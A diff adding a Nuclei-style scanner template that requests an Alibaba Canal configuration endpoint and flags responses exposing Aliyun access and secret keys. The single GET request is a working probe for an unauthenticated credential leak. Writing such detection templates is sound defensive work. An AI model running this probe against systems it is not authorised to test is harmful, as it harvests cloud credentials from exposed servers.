@@ -1,0 +1,28 @@
+id: alibaba-canal-info-leak
+info:
+  name: 'alibaba-canal-info-leak'
+  author: xlens
+  severity: medium
+  reference:
+  - https://my.oschina.net/u/4581879/blog/4753320
+  tags: xlens-seed
+http:
+- method: GET
+  path:
+  - '{{BaseURL}}/api/v1/canal/config/1/1'
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: dsl
+    dsl:
+    - contains(tolower(content_type), 'application/json')
+  - type: word
+    part: body
+    words:
+    - ncanal.aliyun.accessKey
+  - type: word
+    part: body
+    words:
+    - ncanal.aliyun.secretKey
